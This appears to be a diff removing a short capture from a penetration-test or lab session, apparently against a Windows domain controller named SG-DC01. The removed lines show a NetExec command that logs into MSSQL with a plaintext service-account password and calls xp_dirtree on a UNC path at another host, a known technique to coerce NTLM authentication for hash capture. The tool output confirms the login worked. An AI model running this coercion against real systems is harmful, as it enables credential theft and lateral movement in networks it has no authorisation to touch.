@@ -1,4 +1,0 @@
-$ nxc mssql 10.0.27.87 -u svc_mssql -p 'Shadowgate2!2026' -d shadowgate.local -q "EXEC master..xp_dirtree '\\\\10.200.150.159\\shadow';" 
-
-MSSQL                    10.0.27.87      1433   SG-DC01          [*] Windows 10 / Server 2019 Build 17763 (name:SG-DC01) (domain:shadowgate.local) (EncryptionReq:False)
-MSSQL                    10.0.27.87      1433   SG-DC01          [+] shadowgate.local\svc_mssql:Shadowgate2!2026 
